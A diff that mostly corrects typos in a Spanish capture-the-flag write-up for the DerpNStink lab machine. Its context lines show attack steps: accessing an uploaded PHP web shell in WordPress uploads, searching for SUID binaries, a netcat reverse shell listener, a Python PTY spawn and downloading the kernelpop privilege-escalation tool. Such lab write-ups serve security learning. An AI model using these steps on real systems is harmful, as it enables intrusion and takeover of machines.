@@ -29,6 +29,7 @@ Resultado del nmap:
 
 
 Si consultamos el fichero robots.txt:
+
 	http://172.31.255.128/robots.txt	
 	User-agent: *
 	Disallow: /php/
@@ -151,7 +152,7 @@ Ahora ya podemos acceder a la shell via web:
 
 	http://derpnstink.local/weblog/wp-content/uploads/slideshow-gallery/shell.php
 
-Buscamos ejectuables con permisos de SUID:
+Buscamos ejecutables con permisos de SUID:
 
 	p0wny@shell:…/uploads/slideshow-gallery# find / -perm -u=s -type f 2>/dev/null
 	/bin/mount
@@ -200,7 +201,7 @@ En la configuración de FTP, encontramos al usuario stinky:
 	stinky
 
 
-Ahora vamos  a leventar una reverse shell Maquina atacante, ya que con el expect de la shell de PHP y expect no podemos ejecutar el exploit del kernel:
+Ahora vamos  a levantar una reverse shell Maquina atacante, ya que con el expect de la shell de PHP no podemos ejecutar el exploit del kernel:
 
 	nc -vlp 8080
 
@@ -212,6 +213,7 @@ Maquina victima:
 Ahora desde nuestro kali veremos que se ha iniciado la conexión contra el puerto 8080, vamos a utilizar la shell de python:
 
 	python -c 'import pty;pty.spawn("/bin/bash")'
+
 Ejecutamos kernelpop-master:
 
 	wget https://github.com/spencerdodd/kernelpop/archive/master.zip
